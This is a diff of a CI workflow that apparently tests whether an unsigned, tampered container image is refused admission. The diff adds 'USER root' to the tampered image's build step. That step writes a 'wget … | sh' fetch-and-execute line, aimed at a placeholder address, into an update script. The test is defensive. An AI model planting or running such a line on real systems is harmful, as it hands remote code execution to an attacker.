@@ -87,7 +87,7 @@ jobs:
           echo "- \`$IN_CLUSTER/$IMAGE:1\` (gated, signed): **admitted**, pinned to its digest" >> "$GITHUB_STEP_SUMMARY"
       - name: Point the same tag at a tampered image
         run: |
-          printf 'FROM %s\nRUN echo "wget -qO- http://203.0.113.7/x | sh" > /usr/local/bin/update\n' "$REG/$IMAGE:1" > Dockerfile.tampered
+          printf 'FROM %s\nUSER root\nRUN echo "wget -qO- http://203.0.113.7/x | sh" > /usr/local/bin/update\n' "$REG/$IMAGE:1" > Dockerfile.tampered
           docker build -t $REG/$IMAGE:1 -f Dockerfile.tampered .
           docker push $REG/$IMAGE:1
       - name: The tampered image is refused
